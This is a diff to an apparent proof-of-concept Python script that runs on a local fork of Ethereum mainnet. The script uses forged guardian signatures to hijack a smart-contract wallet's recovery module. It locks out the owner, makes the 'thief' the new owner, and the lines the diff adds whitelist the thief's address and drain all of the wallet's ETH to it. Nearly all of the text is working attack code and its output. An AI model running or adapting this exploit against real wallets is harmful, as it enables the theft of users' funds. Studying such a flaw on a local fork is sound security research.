@@ -105,13 +105,25 @@ def attack(w, exposed):
     n = view(MODULE, "getNonce(address)", ["uint256"], w)[0] + 1
     need = lambda d: view(MODULE, "getRequiredSignatures(address,bytes)", ["uint256", "uint8"], w, raw(d))[0]
     print(f"\n## {w}: {len(guardians)} guardians, {len(exposed)} exposed, {need(recover)} needed to replace the owner")
-    print("before: the owner's multiCall (an empty list)", relay(w, move, n, [own]))
+    eth = lambda a: int(rpc("eth_getBalance", [a, "latest"]), 16)
+    def pay(to): return call("multiCall(address,(address,uint256,bytes)[])", w, [(to, eth(w), b"")])
+    safe, loot = "0x" + "5afe".rjust(40, "0"), addr(thief)
+    print(f"it holds {eth(w) / 1e18:.4f} ETH")
+    print("0. before an attack")
+    first = rpc("evm_snapshot", [])
+    print("  the owner sends all its ETH to a new address:", relay(w, pay(safe), n, [own]))
+    print("  the owner adds the address to the trusted list:", "accepted" if send(addr(own), MODULE, call("addToWhitelist(address,address)", w, safe))[0] else "refused")
+    ahead(35); print("  after 35 hours he sends:", relay(w, pay(safe), n + 1, [own]))
+    ahead(2); print("  after 37 hours he sends:", relay(w, pay(safe), n + 2, [own]), f"- left: {eth(w)}, arrived: {eth(safe) / 1e18:.4f}")
+    rpc("evm_revert", [first])
+    print("  any order at all (an empty list):", relay(w, move, n, [own]))
     if len(forged) > 1: print("one forged guardian fewer starts a recovery:", relay(w, recover, 1, forged[:-1]))
     now = int(rpc("eth_getBlockByNumber", ["latest", False])["timestamp"], 16)
     print("the forged guardians start a recovery:", relay(w, recover, 1, forged))
     _, after, _ = view(MODULE, "getRecovery(address)", ["address", "uint64", "uint32"], w)
     print(f"  the wallet is locked: {locked(w)}, for {round((view(MODULE, 'getLock(address)', ['uint64'], w)[0] - now) / 3600)} hours; the new owner can be set after {round((after - now) / 3600)} hours")
-    print("the owner's multiCall:", relay(w, move, n + 1, [own]))
+    print("the owner's multiCall (an empty list):", relay(w, move, n + 1, [own]))
+    print("the owner adds a trusted address:", send(addr(own), MODULE, call("addToWhitelist(address,address)", w, safe))[1] or "accepted")
     print("the owner cancels alone:", relay(w, cancel, 2, [own]), f"- a cancel needs {need(cancel)} signatures")
     for k in forged:
         r, _ = send(addr(own), MODULE, call("revokeGuardian(address,address)", w, addr(k)))
@@ -123,7 +135,9 @@ def attack(w, exposed):
     print("A. nobody helps the owner")
     ahead(37); print("  after 37 hours the revocations are confirmed:", all(r for r, _ in confirm()))
     ahead(12); print("  after 49 hours anyone finishes the recovery:", finalize(w), "- the owner is the thief:", owner(w) == addr(thief))
-    print("  the thief's multiCall:", relay(w, move, n + 2, [thief]))
+    rpc("anvil_setBalance", [loot, hex(10**18)])
+    assert send(loot, MODULE, call("addToWhitelist(address,address)", w, loot))[0]; spent = eth(loot)
+    ahead(37); print("  he trusts his own address and, 37 hours later, sends himself all the ETH:", relay(w, pay(loot), n + 2, [thief]), f"- taken: {(eth(loot) - spent) / 1e18:.4f}, left: {eth(w)}")
     rpc("evm_revert", [start]); start = rpc("evm_snapshot", [])
 
     print(f"B. the owner and {len(team) - 1} honest guardian(s) cancel at once")
@@ -136,7 +150,7 @@ def attack(w, exposed):
     ahead(2); print("  after 37 hours they can:", all(r for r, _ in confirm()))
     print("  the cancel:", relay(w, cancel, 3, team), "- locked:", locked(w))
     print("  the forged guardians start again:", relay(w, recover, 4, forged))
-    print("  the owner's multiCall:", relay(w, move, n + 2, [own]))
+    print("  the owner's multiCall (an empty list):", relay(w, move, n + 2, [own]))
 
 
 node = subprocess.Popen([os.environ.get("ANVIL", "anvil"), "--fork-url", os.environ["ETH_RPC_URL"], "--fork-block-number", "26588000",
